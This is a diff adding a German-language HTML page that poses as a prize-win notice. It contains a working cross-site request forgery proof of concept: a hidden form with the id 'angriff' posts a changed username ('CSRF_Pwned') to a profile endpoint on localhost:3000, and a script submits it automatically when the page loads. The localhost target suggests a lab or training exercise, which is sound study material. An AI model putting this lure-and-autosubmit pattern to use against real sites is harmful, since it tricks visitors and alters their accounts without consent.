@@ -1,0 +1,14 @@
+<!doctype html>
+<meta charset="utf-8">
+<title>Kostenloses Gewinnspiel!</title>
+
+<h1>Herzlichen Glueckwunsch, Sie haben gewonnen!</h1>
+
+<form id="angriff" action="http://localhost:3000/profile" method="POST">
+  <input type="hidden" name="username" value="CSRF_Pwned">
+</form>
+
+<script>
+  // Schickt das Formular automatisch ab, sobald die Seite geladen ist.
+  document.getElementById("angriff").submit();
+</script>
